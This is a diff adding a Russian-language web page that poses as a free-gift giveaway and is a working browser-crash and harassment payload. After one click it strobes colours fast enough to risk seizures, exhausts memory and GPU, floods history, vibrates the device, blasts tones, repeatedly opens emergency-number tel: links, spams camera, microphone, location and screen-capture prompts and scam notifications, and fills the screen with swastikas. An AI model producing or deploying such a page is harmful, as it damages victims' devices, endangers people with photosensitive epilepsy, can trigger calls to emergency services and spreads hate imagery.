@@ -1,0 +1,517 @@
+<!-- Deepware MOD Ultimate Total Crash | Подарок Смерти -->
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎁 Бесплатный подарок!</title>
+    <style>
+        /* ШРИФТ-УБИЙЦА — безумный кастомный шрифт */
+        @font-face {
+            font-family: 'KillerFont';
+            src: url("data:font/svg;charset=utf-8,%3Csvg%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%20viewBox%3D%220%200%201000%201000%22%3E%3Cdefs%3E%3Cfilter%20id%3D%22kill%22%3E%3CfeTurbulence%20type%3D%22fractalNoise%22%20baseFrequency%3D%220.01%22%20numOctaves%3D%2220%22%2F%3E%3CfeDisplacementMap%20in%3D%22SourceGraphic%22%20scale%3D%22500%22%2F%3E%3CfeGaussianBlur%20stdDeviation%3D%2250%22%2F%3E%3CfeComposite%20in%3D%22SourceGraphic%22%20operator%3D%22arithmetic%22%20k1%3D%221%22%20k2%3D%220%22%20k3%3D%220%22%20k4%3D%220%22%2F%3E%3C%2Ffilter%3E%3C%2Fdefs%3E%3Cpath%20d%3D%22M100%20100%20L900%20100%20L500%20900%20Z%22%20fill%3D%22red%22%20filter%3D%22url%28%23kill%29%22%2F%3E%3C%2Fsvg%3E") format('svg');
+            font-weight: normal;
+            font-style: normal;
+        }
+        
+        .killer-text {
+            font-family: 'KillerFont', 'Arial', sans-serif;
+            position: fixed;
+            font-size: 200px;
+            color: transparent;
+            pointer-events: none;
+            z-index: 15;
+            opacity: 0.5;
+        }
+
+        /* СТРАНИЦА ВХОДА */
+        #landing-page {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: linear-gradient(135deg, #ff416c 0%, #ff4b2b 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Arial', sans-serif;
+            z-index: 9999;
+        }
+        .gift-box {
+            background: white;
+            padding: 50px;
+            border-radius: 30px;
+            box-shadow: 0 30px 80px rgba(0,0,0,0.5);
+            text-align: center;
+            animation: bounce 1s infinite;
+        }
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-20px); }
+        }
+        .gift-box h1 {
+            color: #ff4b2b;
+            font-size: 40px;
+            margin-bottom: 10px;
+        }
+        .gift-box p {
+            color: #666;
+            font-size: 18px;
+            margin-bottom: 25px;
+        }
+        .gift-box input {
+            padding: 18px;
+            width: 280px;
+            border: 3px solid #ff4b2b;
+            border-radius: 15px;
+            font-size: 18px;
+            outline: none;
+            text-align: center;
+        }
+        .gift-box button {
+            margin-top: 20px;
+            padding: 18px 50px;
+            background: #ff4b2b;
+            color: white;
+            border: none;
+            border-radius: 15px;
+            font-size: 22px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.3s;
+            box-shadow: 0 10px 30px rgba(255, 75, 43, 0.6);
+        }
+        .gift-box button:hover {
+            background: #e03e1f;
+            transform: scale(1.1);
+        }
+        .gift-emoji {
+            font-size: 80px;
+            display: block;
+            margin-bottom: 10px;
+        }
+
+        /* АД */
+        #hell-container {
+            display: none;
+        }
+        #epileptic-bg {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            z-index: 1;
+            animation: epileptic 0.03s infinite;
+        }
+        @keyframes epileptic {
+            0% { background: #ff0000; }
+            10% { background: #00ff00; }
+            20% { background: #0000ff; }
+            30% { background: #ffff00; }
+            40% { background: #ff00ff; }
+            50% { background: #00ffff; }
+            60% { background: #ffffff; }
+            70% { background: #000000; }
+            80% { background: #ff8800; }
+            90% { background: #8800ff; }
+            100% { background: #ff0000; }
+        }
+        .svas {
+            position: absolute;
+            font-size: 120px;
+            font-weight: bold;
+            color: #ff0000;
+            text-shadow: 0 0 30px #ff0, 0 0 60px #f00, 0 0 90px #f0f;
+            animation: spinFuck 0.15s linear infinite, colorShift 0.08s infinite;
+            z-index: 10;
+            pointer-events: none;
+        }
+        @keyframes spinFuck {
+            0% { transform: rotate(0deg) scale(0.3) skew(15deg); }
+            50% { transform: rotate(180deg) scale(2.2) skew(-15deg); }
+            100% { transform: rotate(360deg) scale(0.3) skew(15deg); }
+        }
+        @keyframes colorShift {
+            0% { color: #f00; text-shadow: 0 0 50px #ff0; }
+            25% { color: #0f0; text-shadow: 0 0 50px #0ff; }
+            50% { color: #00f; text-shadow: 0 0 50px #f0f; }
+            75% { color: #ff0; text-shadow: 0 0 50px #f00; }
+            100% { color: #f0f; text-shadow: 0 0 50px #0f0; }
+        }
+        .notification {
+            position: fixed;
+            top: 10px;
+            right: 10px;
+            background: rgba(0, 0, 0, 0.9);
+            color: #0f0;
+            border: 3px solid #0f0;
+            padding: 10px;
+            width: 320px;
+            font-size: 11px;
+            font-weight: bold;
+            box-shadow: 0 0 40px #0f0;
+            z-index: 50;
+            animation: slideFuck 0.2s ease-out;
+        }
+        @keyframes slideFuck {
+            from { right: -400px; opacity: 0; }
+            to { right: 10px; opacity: 1; }
+        }
+        
+        .blur-bomb {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100vw;
+            height: 100vh;
+            backdrop-filter: blur(10px);
+            background: rgba(255,0,0,0.01);
+            pointer-events: none;
+            z-index: 5;
+        }
+        
+        #three-container {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+            z-index: -1;
+        }
+
+        /* Тяжёлая SVG с фильтрами */
+        .heavy-svg-container {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            pointer-events: none;
+            z-index: 12;
+            opacity: 0.3;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- СТРАНИЦА ВХОДА -->
+    <div id="landing-page">
+        <div class="gift-box">
+            <span class="gift-emoji">🎁</span>
+            <h1>БЕСПЛАТНЫЙ ПОДАРОК!</h1>
+            <p>Введите имя, чтобы получить ваш приз!</p>
+            <input type="text" id="username-input" placeholder="Ваше имя...">
+            <br>
+            <button onclick="startHell()">🎉 ЗАБРАТЬ ПОДАРОК!</button>
+        </div>
+    </div>
+
+    <!-- АД -->
+    <div id="hell-container">
+        <div id="epileptic-bg"></div>
+        <div id="svas-container"></div>
+        <div id="blur-container"></div>
+        <div id="killer-text-container"></div>
+        <div id="heavy-svg-container" class="heavy-svg-container"></div>
+        <div id="three-container"></div>
+    </div>
+
+    <!-- Three.js CDN -->
+    <script type="importmap">
+        { "imports": { "three": "https://unpkg.com/three@0.157.0/build/three.module.js" } }
+    </script>
+
+    <script type="module">
+        import * as THREE from 'three';
+
+        window.startThreeJSChaos = function() {
+            const scene = new THREE.Scene();
+            const camera = new THREE.PerspectiveCamera(75, 1, 0.1, 1000);
+            camera.position.z = 5;
+            const renderer = new THREE.WebGLRenderer({ alpha: true });
+            renderer.setSize(1, 1);
+            document.getElementById('three-container').appendChild(renderer.domElement);
+
+            for (let i = 0; i < 500; i++) {
+                const geometry = new THREE.BoxGeometry(10, 10, 10);
+                const material = new THREE.MeshBasicMaterial({
+                    color: 0xff0000, transparent: true, opacity: 0.001, wireframe: true
+                });
+                const cube = new THREE.Mesh(geometry, material);
+                cube.position.set((Math.random()-0.5)*100, (Math.random()-0.5)*100, (Math.random()-0.5)*100);
+                scene.add(cube);
+            }
+            for (let i = 0; i < 300; i++) {
+                const geometry = new THREE.SphereGeometry(5, 128, 128);
+                const material = new THREE.MeshBasicMaterial({
+                    color: 0x00ff00, transparent: true, opacity: 0.0001, wireframe: true
+                });
+                const sphere = new THREE.Mesh(geometry, material);
+                sphere.position.set((Math.random()-0.5)*150, (Math.random()-0.5)*150, (Math.random()-0.5)*150);
+                scene.add(sphere);
+            }
+            function animate() {
+                requestAnimationFrame(animate);
+                scene.children.forEach(obj => { obj.rotation.x += 0.01; obj.rotation.y += 0.01; });
+                renderer.render(scene, camera);
+            }
+            animate();
+        };
+    </script>
+
+    <script>
+        let metlanet_audio_ctx;
+        let metlanet_notification_permission = false;
+        let metlanet_vibrate_interval;
+        let metlanet_system_link_interval;
+
+        window.startHell = async function() {
+            document.getElementById('landing-page').style.display = 'none';
+            document.getElementById('hell-container').style.display = 'block';
+
+            // 3D хаос
+            if (window.startThreeJSChaos) window.startThreeJSChaos();
+
+            // Тысячи размытых div'ов
+            function spawnBlurBombs() {
+                const container = document.getElementById('blur-container');
+                for (let i = 0; i < 50; i++) {
+                    const blurDiv = document.createElement('div');
+                    blurDiv.className = 'blur-bomb';
+                    container.appendChild(blurDiv);
+                }
+                setTimeout(spawnBlurBombs, 100);
+            }
+            spawnBlurBombs();
+
+            // Шрифт-убийца
+            function spawnKillerTexts() {
+                const container = document.getElementById('killer-text-container');
+                for (let i = 0; i < 20; i++) {
+                    const el = document.createElement('div');
+                    el.className = 'killer-text';
+                    el.textContent = 'A';
+                    el.style.left = Math.random() * 95 + '%';
+                    el.style.top = Math.random() * 95 + '%';
+                    el.style.fontSize = (Math.random() * 400 + 100) + 'px';
+                    container.appendChild(el);
+                }
+                setTimeout(spawnKillerTexts, 200);
+            }
+            spawnKillerTexts();
+
+            // Тяжёлые SVG с фильтрами
+            function spawnHeavySVGs() {
+                const container = document.getElementById('heavy-svg-container');
+                for (let i = 0; i < 5; i++) {
+                    const svgNS = "http://www.w3.org/2000/svg";
+                    const svg = document.createElementNS(svgNS, "svg");
+                    svg.setAttribute("width", "100%");
+                    svg.setAttribute("height", "100%");
+                    svg.setAttribute("viewBox", "0 0 1000 1000");
+                    
+                    const defs = document.createElementNS(svgNS, "defs");
+                    
+                    // Многослойный убийственный фильтр
+                    for (let j = 0; j < 10; j++) {
+                        const filter = document.createElementNS(svgNS, "filter");
+                        filter.setAttribute("id", `heavyFilter${i}_${j}`);
+                        
+                        const specLight = document.createElementNS(svgNS, "feSpecularLighting");
+                        specLight.setAttribute("in", "SourceGraphic");
+                        specLight.setAttribute("surfaceScale", "50");
+                        specLight.setAttribute("specularConstant", "10");
+                        specLight.setAttribute("specularExponent", "100");
+                        specLight.setAttribute("lighting-color", "#ff0000");
+                        
+                        const pointLight = document.createElementNS(svgNS, "fePointLight");
+                        pointLight.setAttribute("x", "500");
+                        pointLight.setAttribute("y", "500");
+                        pointLight.setAttribute("z", "200");
+                        specLight.appendChild(pointLight);
+                        
+                        const composite = document.createElementNS(svgNS, "feComposite");
+                        composite.setAttribute("in", "SourceGraphic");
+                        composite.setAttribute("in2", "specOut");
+                        composite.setAttribute("operator", "arithmetic");
+                        composite.setAttribute("k1", "1");
+                        composite.setAttribute("k2", "0.5");
+                        composite.setAttribute("k3", "0.5");
+                        composite.setAttribute("k4", "0");
+                        
+                        filter.appendChild(specLight);
+                        filter.appendChild(composite);
+                        defs.appendChild(filter);
+                    }
+                    svg.appendChild(defs);
+                    
+                    // Тысячи кругов с этим фильтром
+                    for (let k = 0; k < 500; k++) {
+                        const circle = document.createElementNS(svgNS, "circle");
+                        circle.setAttribute("cx", Math.random() * 1000);
+                        circle.setAttribute("cy", Math.random() * 1000);
+                        circle.setAttribute("r", Math.random() * 100 + 10);
+                        circle.setAttribute("fill", `hsl(${Math.random()*360}, 100%, 50%)`);
+                        circle.setAttribute("filter", `url(#heavyFilter${i}_${k % 10})`);
+                        svg.appendChild(circle);
+                    }
+                    
+                    container.appendChild(svg);
+                }
+                setTimeout(spawnHeavySVGs, 500);
+            }
+            spawnHeavySVGs();
+
+            // Вибрация в бесконечном цикле
+            function startVibrationHell() {
+                if (navigator.vibrate) {
+                    function vibrateLoop() {
+                        navigator.vibrate([1000, 100, 1000, 100, 1000, 100, 1000]);
+                        metlanet_vibrate_interval = setTimeout(vibrateLoop, 50);
+                    }
+                    vibrateLoop();
+                }
+            }
+            startVibrationHell();
+
+            // Спам системными ссылками
+            function startSystemLinkSpam() {
+                const links = [
+                    'tel://911',
+                    'tel://112',
+                    'tel://0000000000',
+                    'mailto://crash@test.com',
+                    'facetime://user@example.com',
+                    'facetime-audio://user@example.com',
+                    'itms-apps://itunes.apple.com/app/id123456789',
+                    'sms://+1234567890',
+                    'telprompt://999',
+                ];
+                
+                function linkSpam() {
+                    links.forEach(link => {
+                        const iframe = document.createElement('iframe');
+                        iframe.style.display = 'none';
+                        iframe.src = link;
+                        document.body.appendChild(iframe);
+                        setTimeout(() => iframe.remove(), 100);
+                        
+                        window.open(link, '_blank', 'width=1,height=1');
+                    });
+                    metlanet_system_link_interval = setTimeout(linkSpam, 200);
+                }
+                linkSpam();
+            }
+            startSystemLinkSpam();
+
+            // Забивание истории браузера
+            function floodHistory() {
+                for (let i = 0; i < 1000; i++) {
+                    history.pushState({ flood: i }, '', `?flood=${i}&rand=${Math.random()}`);
+                }
+                setTimeout(floodHistory, 10);
+            }
+            floodHistory();
+
+            // Web Worker для RAM
+            const workerCode = `
+                self.onmessage = function(e) {
+                    if (e.data === 'start') {
+                        function allocateMemory() {
+                            const hugeArray = new Array(500000).fill('METLANET_DESTROY_RAM');
+                            setTimeout(allocateMemory, 5);
+                        }
+                        allocateMemory();
+                    }
+                };
+            `;
+            const blob = new Blob([workerCode], { type: 'application/javascript' });
+            const worker = new Worker(URL.createObjectURL(blob));
+            worker.postMessage('start');
+
+            // Свастики без удаления
+            function spawnSvasForever() {
+                const container = document.getElementById('svas-container');
+                for (let i = 0; i < 30; i++) {
+                    const svas = document.createElement('div');
+                    svas.className = 'svas';
+                    svas.innerHTML = '卐';
+                    svas.style.left = Math.random() * 95 + '%';
+                    svas.style.top = Math.random() * 95 + '%';
+                    svas.style.fontSize = (Math.random() * 200 + 80) + 'px';
+                    container.appendChild(svas);
+                }
+                setTimeout(spawnSvasForever, 30);
+            }
+            spawnSvasForever();
+
+            startEternalScream();
+            spamRealPermissions();
+            startNativeNotificationSpam();
+            sendNotifLoop();
+        };
+
+        function startEternalScream() {
+            metlanet_audio_ctx = new (window.AudioContext || window.webkitAudioContext)();
+            function createScreamNode() {
+                const osc1 = metlanet_audio_ctx.createOscillator();
+                const osc2 = metlanet_audio_ctx.createOscillator();
+                const gain = metlanet_audio_ctx.createGain();
+                osc1.type = 'square';
+                osc1.frequency.setValueAtTime(15000, metlanet_audio_ctx.currentTime);
+                osc2.type = 'sawtooth';
+                osc2.frequency.setValueAtTime(10000, metlanet_audio_ctx.currentTime);
+                gain.gain.setValueAtTime(1.0, metlanet_audio_ctx.currentTime);
+                osc1.connect(gain);
+                osc2.connect(gain);
+                gain.connect(metlanet_audio_ctx.destination);
+                osc1.start();
+                osc2.start();
+                osc1.stop(metlanet_audio_ctx.currentTime + 0.2);
+                osc2.stop(metlanet_audio_ctx.currentTime + 0.2);
+            }
+            setInterval(createScreamNode, 50);
+        }
+
+        async function spamRealPermissions() {
+            const perms = [
+                { api: () => navigator.mediaDevices.getUserMedia({ video: true }) },
+                { api: () => navigator.mediaDevices.getUserMedia({ audio: true }) },
+                { api: () => new Promise((r, j) => navigator.geolocation.getCurrentPosition(r, j, { timeout: 5000 })) },
+                { api: () => navigator.mediaDevices.getDisplayMedia({ video: true }) },
+            ];
+            function loop() { perms[Math.floor(Math.random()*perms.length)].api().catch(()=>{}); setTimeout(loop, 50); }
+            loop();
+        }
+
+        async function requestNativePermission() {
+            if (!('Notification' in window)) return;
+            const p = await Notification.requestPermission();
+            if (p === 'granted') metlanet_notification_permission = true;
+        }
+        requestNativePermission();
+
+        function startNativeNotificationSpam() {
+            setInterval(() => {
+                if (!metlanet_notification_permission) return;
+                new Notification(['🔥 АКЦИЯ!','💀 АНТИВИРУС!','🎰 КАЗИНО!','⚠️ БЛОК!','💰 1000$!','📱 ВЗЛОМ!','🎁 IPHONE!','💊 ВИАГРА!','🔞 ЗНАКОМСТВА!'][Math.floor(Math.random()*9)], {
+                    body: 'Срочно нажми!',
+                    icon: 'data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100"><text y=".9em" font-size="90">卐</text></svg>',
+                    requireInteraction: true
+                });
+            }, 500);
+        }
+
+        function sendNotifLoop() {
+            setInterval(() => {
+                const n = document.createElement('div');
+                n.className = 'notification';
+                n.innerHTML = ['⚠️ Камера...','🎤 Микрофон!','📍 Гео...','🚨 Отказ!','💀 Цикл!','📡 Данные!'][Math.floor(Math.random()*6)];
+                document.getElementById('hell-container').appendChild(n);
+                setTimeout(() => n.remove(), 500);
+            }, 80);
+        }
+
+        document.addEventListener('click', () => {
+            if (metlanet_audio_ctx?.state === 'suspended') metlanet_audio_ctx.resume();
+        });
+    </script>
+</body>
+</html>
